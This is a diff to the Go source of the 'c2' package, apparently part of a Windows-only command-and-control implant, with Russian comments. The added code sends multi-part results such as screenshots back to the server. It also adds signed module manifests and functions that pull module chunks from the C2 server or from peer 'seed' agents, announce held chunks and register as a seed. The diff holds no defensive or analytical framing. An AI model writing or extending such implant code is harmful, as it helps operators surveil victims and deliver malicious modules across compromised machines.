@@ -1,6 +1,6 @@
 //go:build windows
 
-// Package c2 — HTTPS-транспорт агента (poll/result).
+// Package c2 — HTTPS-транспорт агента (poll/result, модули).
 package c2
 
 import (
@@ -35,6 +35,8 @@ func (t *Task) Str() string {
 // Result — ответ на задачу.
 type Result struct {
 	TaskID string `json:"task_id"`
+	Index  int    `json:"index,omitempty"` // номер части (скриншоты)
+	Total  int    `json:"total,omitempty"` // всего частей
 	Output any    `json:"output,omitempty"`
 	Error  string `json:"error,omitempty"`
 }
@@ -87,6 +89,20 @@ func (c *Client) SetKey(key string) { c.key = key }
 
 // Key — текущий per-agent токен.
 func (c *Client) Key() string { return c.key }
+
+func (c *Client) send(req *http.Request, timeout time.Duration) ([]byte, error) {
+	client := &http.Client{Timeout: timeout, Transport: c.http.Transport}
+	resp, err := client.Do(req)
+	if err != nil {
+		return nil, err
+	}
+	defer resp.Body.Close()
+	if resp.StatusCode != http.StatusOK {
+		msg, _ := io.ReadAll(io.LimitReader(resp.Body, 512))
+		return nil, &StatusError{Code: resp.StatusCode, Msg: string(bytes.TrimSpace(msg))}
+	}
+	return io.ReadAll(resp.Body)
+}
 
 func (c *Client) do(method, path string, body any, out any) error {
 	var rd io.Reader
@@ -152,4 +168,73 @@ func (c *Client) NextTask(agentID string) (*Task, error) {
 		return nil, err
 	}
 	return out.Task, nil
+}
+
+// ModuleManifest — подписанный манифест модуля (поля протокола SWARM).
+type ModuleManifest struct {
+	ModuleID  string   `json:"module_id"`
+	Name      string   `json:"name"`
+	Version   string   `json:"version"`
+	Size      int64    `json:"size"`
+	ChunkSize int      `json:"chunk_size"`
+	Chunks    int      `json:"chunks"`
+	TreeHash  string   `json:"tree_hash"`
+	Pub       string   `json:"pub"`
+	Sig       string   `json:"sig"`
+	Hashes    []string `json:"hashes"`
+}
+
+// Meta — манифест + карта чанк → узлы.
+type Meta struct {
+	Manifest  ModuleManifest      `json:"manifest"`
+	Peers     map[string][]string `json:"peers"`
+	ServerHas bool                `json:"server_has"`
+}
+
+// ModuleMeta запрашивает манифест и маршруты у сервера.
+func (c *Client) ModuleMeta(moduleID string) (*Meta, error) {
+	var out Meta
+	if err := c.do(http.MethodGet, "/api/swarm/meta/"+moduleID, nil, &out); err != nil {
+		return nil, err
+	}
+	if out.Peers == nil {
+		out.Peers = map[string][]string{}
+	}
+	return &out, nil
+}
+
+// FetchChunk качает чанк у сервера.
+func (c *Client) FetchChunk(moduleID string, n int) ([]byte, error) {
+	req, err := http.NewRequest(http.MethodGet, fmt.Sprintf("%s/api/swarm/chunk/%s/%d", c.base, moduleID, n), nil)
+	if err != nil {
+		return nil, err
+	}
+	if c.key != "" {
+		req.Header.Set("X-Key", c.key)
+	} else {
+		req.Header.Set("X-Secret", c.secret)
+	}
+	return c.send(req, 30*time.Second)
+}
+
+// FetchChunkFrom качает чанк у агента-сида (адрес сервера + его токен).
+func (c *Client) FetchChunkFrom(moduleID string, n int, base, key string) ([]byte, error) {
+	req, err := http.NewRequest(http.MethodGet, fmt.Sprintf("%s/api/swarm/chunk/%s/%d", base, moduleID, n), nil)
+	if err != nil {
+		return nil, err
+	}
+	if key != "" {
+		req.Header.Set("X-Key", key)
+	}
+	return c.send(req, 15*time.Second)
+}
+
+// Announce заявляет чанки, которые агент держит.
+func (c *Client) Announce(agentID, moduleID string, chunks []int) error {
+	return c.PostJSON("/api/swarm/announce/"+agentID, map[string]any{"module_id": moduleID, "chunks": chunks}, nil)
+}
+
+// Serve — отметка «работаю сид-бордом».
+func (c *Client) Serve(agentID string) error {
+	return c.PostJSON("/api/swarm/serve/"+agentID, nil, nil)
 }
